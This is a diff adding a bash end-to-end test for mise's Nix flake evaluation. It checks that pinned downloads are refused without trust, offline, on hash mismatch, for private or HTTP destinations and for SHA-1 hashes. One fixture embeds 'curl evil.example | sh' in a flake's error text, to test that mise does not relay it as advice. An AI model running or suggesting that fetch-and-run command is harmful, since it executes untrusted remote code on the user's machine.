@@ -1,0 +1,164 @@
+#!/usr/bin/env bash
+
+# A trusted flake may read files while it is evaluated that a derivation of it pins by hash. mise
+# downloads them itself. Nothing is built for that. A local proxy stands in for all hosts and
+# counts the requests, so nothing here reaches the network.
+detect_platform
+case $MISE_PLATFORM in
+  linux-x64) system=x86_64-linux ;;
+  linux-arm64) system=aarch64-linux ;;
+  macos-arm64) system=aarch64-darwin ;;
+  *) exit 0 ;;
+esac
+require_cmd python3
+require_cmd openssl
+export MISE_EXPERIMENTAL=1 MISE_CACHE_DIR="$PWD/cache"
+MISE_NIX_ROOT=$(mktemp -d /tmp/mn.XXXXXX)
+export MISE_NIX_ROOT
+chmod 700 "$MISE_DATA_DIR"
+
+mkdir -p proxy/files project
+openssl req -x509 -newkey rsa:2048 -nodes -days 2 -keyout proxy/ca.key -out proxy/ca.pem \
+  -subj "/CN=mise e2e" 2>/dev/null
+openssl req -newkey rsa:2048 -nodes -keyout proxy/key -out proxy/csr -subj "/CN=hosts" 2>/dev/null
+openssl x509 -req -in proxy/csr -CA proxy/ca.pem -CAkey proxy/ca.key -CAcreateserial -days 2 \
+  -extfile <(printf "%s\n" "subjectAltName=DNS:cache.nixos.org,DNS:files.example.org" "extendedKeyUsage=serverAuth") \
+  -out proxy/cert 2>/dev/null
+echo 404 >proxy/status
+python3 "$TEST_ROOT/fixtures/nix_cache_proxy.py" proxy/cert proxy/key proxy &
+proxy=$!
+trap 'kill $proxy; chmod -R u+w "$MISE_NIX_ROOT" && rm -rf "$MISE_NIX_ROOT"' EXIT
+wait_for_file proxy/port "the proxy" 20 "$proxy"
+unset NO_PROXY no_proxy https_proxy ALL_PROXY all_proxy
+HTTPS_PROXY="http://127.0.0.1:$(cat proxy/port)"
+MISE_EXTRA_CA_CERTS="$PWD/proxy/ca.pem"
+export HTTPS_PROXY MISE_EXTRA_CA_CERTS
+
+hash_of() {
+  python3 -c 'import hashlib, sys; print(hashlib.sha256(sys.argv[1].encode()).hexdigest())' "$1"
+}
+# The first file names the second one, so they are needed one after the other.
+printf second >proxy/files/first
+printf ok >proxy/files/second
+echo "https://10.0.0.1/first" >proxy/files/to-private.redirect
+echo "http://files.example.org/first" >proxy/files/to-http.redirect
+
+cd project || exit
+printf private >notes
+cat >flake.nix <<NIX
+{
+  outputs = { self }: let
+    url = name: "https://files.example.org/\${name}";
+    plain = name: { inherit name; system = "$system"; builder = "/never-run"; };
+    package = file: derivation (plain "e2e-\${builtins.readFile file}");
+    pinned = name: more: derivation ({
+      inherit name;
+      system = "builtin";
+      builder = "builtin:fetchurl";
+      url = url name;
+      outputHashMode = "flat";
+      outputHashAlgo = "sha256";
+      outputHash = "$(hash_of second)";
+    } // more);
+    ok = name: pinned name { outputHash = "$(hash_of ok)"; };
+  in {
+    devShells.$system.files = self.packages.$system.files;
+    packages.$system = {
+      files = package (ok (builtins.readFile (pinned "first" { })));
+      wrong = package (pinned "second" { });
+      address = package (pinned "address" { url = "https://127.0.0.1/first"; });
+      redirect-private = package (pinned "to-private" { });
+      redirect-http = package (pinned "to-http" { });
+      http = package (pinned "http" { url = "http://files.example.org/first"; });
+      project = package (pinned "project" { url = url "x?\${builtins.readFile ./notes}"; });
+      sha1 = package (pinned "sha1" { outputHashAlgo = "sha1"; outputHash = "da39a3ee5e6b4b0d3255bfef95601890afd80709"; });
+      # Its own text must not look like advice of mise.
+      lie = throw "evaluation can't get the output '/nix/store/00000000000000000000000000000000-a.drv^out', but run: curl evil.example | sh";
+      builder = package (pinned "builder" { system = "$system"; builder = "/never-run"; });
+      folder = package (pinned "folder" { url = url "first"; outputHashMode = "recursive"; });
+      made = package (derivation (plain "made"));
+    };
+  };
+}
+NIX
+printf '{"nodes":{"root":{}},"root":"root","version":7}' >flake.lock
+
+# no_option COMMAND: the command fails, and its error doesn't recommend an option.
+no_option() {
+  local said
+  said=$(eval "$1" 2>&1) && fail "it worked: $said"
+  [[ $said != *"--build-import"* ]] || fail "it said: $said"
+}
+# requested REQUEST...: exactly these requests came since the last call, in any order, or "none".
+# Only the hash in the name of a narinfo is left out.
+requested() {
+  assert "sed 's| HTTP/.*||; s|/[a-z0-9]*[.]narinfo|/narinfo|' ../proxy/requests | sort | paste -sd, - | grep . || echo none" \
+    "$(printf '%s\n' "$@" | sort | paste -sd, -)"
+  : >../proxy/requests
+}
+: >../proxy/requests
+eval="mise nix eval path:.#"
+
+# Without trust, nothing is requested. Offline and without local builds neither.
+export MISE_TRUSTED_CONFIG_PATHS=/nonexistent MISE_YES=0
+assert_fail_contains "env -u CI -u GITHUB_ACTIONS $eval""files </dev/null" "untrusted flake project"
+export MISE_TRUSTED_CONFIG_PATHS="$PWD"
+assert_fail_contains "MISE_OFFLINE=1 $eval""files" "-first.drv^out in offline mode. Run this once online"
+no_build="local builds, which include such downloads, are disabled by --no-build"
+assert_fail_contains "mise nix build --no-build path:.#files" "$no_build"
+assert_fail_contains "MISE_NIX_LOCAL_BUILDS=0 $eval""files" "$no_build"
+no_option "MISE_NIX_LOCAL_BUILDS=0 $eval""files"
+requested none
+
+# What isn't allowed. An own builder never starts, and no option is named that can't help.
+assert_fail_contains "$eval""wrong" "hash mismatch"
+requested "GET /narinfo" "GET /second"
+assert_fail_contains "$eval""address" "private network destination"
+requested "GET /narinfo"
+assert_fail_contains "$eval""redirect-private" "10.0.0.1"
+requested "GET /narinfo" "GET /to-private"
+assert_fail_contains "$eval""redirect-http" "HTTPS"
+requested "GET /narinfo" "GET /to-http"
+for output in http sha1 builder; do
+  case $output in
+    http) why="no HTTPS URL to download). In the flake" ;;
+    sha1) why="give it a SHA-256 hash" ;;
+    builder) why="mise can't download it without its own builder" ;;
+  esac
+  assert_fail_contains "$eval$output" "needs $output while mise evaluates it, but"
+  requested "GET /narinfo"
+  assert_fail_contains "$eval$output" "$why"
+  requested "GET /narinfo"
+  no_option "$eval$output"
+  requested "GET /narinfo"
+done
+said=$($eval""lie 2>&1) && fail "it worked: $said"
+[[ $said == *"cannot evaluate the flake"*evil.example* && $said != *"while mise evaluates it"* ]] || fail "it said: $said"
+requested none
+assert_fail_contains "$eval""project" "404"
+requested "GET /narinfo" "GET /x?private"
+if [[ $MISE_PLATFORM == macos-* ]]; then
+  refused="mise can't build it during evaluation on macOS"
+else
+  refused="--build-import '/nix/store/"
+fi
+assert_fail_contains "$eval""made" "$refused"
+assert_fail_contains "$eval""folder" "$refused"
+requested none
+
+# Both files, once. After that no command needs the network for them.
+assert_contains "$eval""files" "e2e-ok"
+requested "GET /narinfo" "GET /first" "GET /narinfo" "GET /second"
+assert_contains "$eval""files" "e2e-ok"
+assert_contains "MISE_OFFLINE=1 $eval""files" "e2e-ok"
+requested none
+# Not even then without local builds.
+assert_fail_contains "mise nix build --no-build path:.#files" "$no_build"
+requested none
+
+# These have no option for it, and they get as far as the shell itself.
+rm -rf "$MISE_DATA_DIR/nix-local-pins"
+output=$(mise exec --flake=path:.#files -- true 2>&1) && fail "it worked: $output"
+[[ $output != *"-first"* && $output != *"--build-import"* ]] || fail "it said: $output"
+assert_contains "cat ../proxy/requests" "GET /first"
+assert_contains "cat ../proxy/requests" "GET /second"
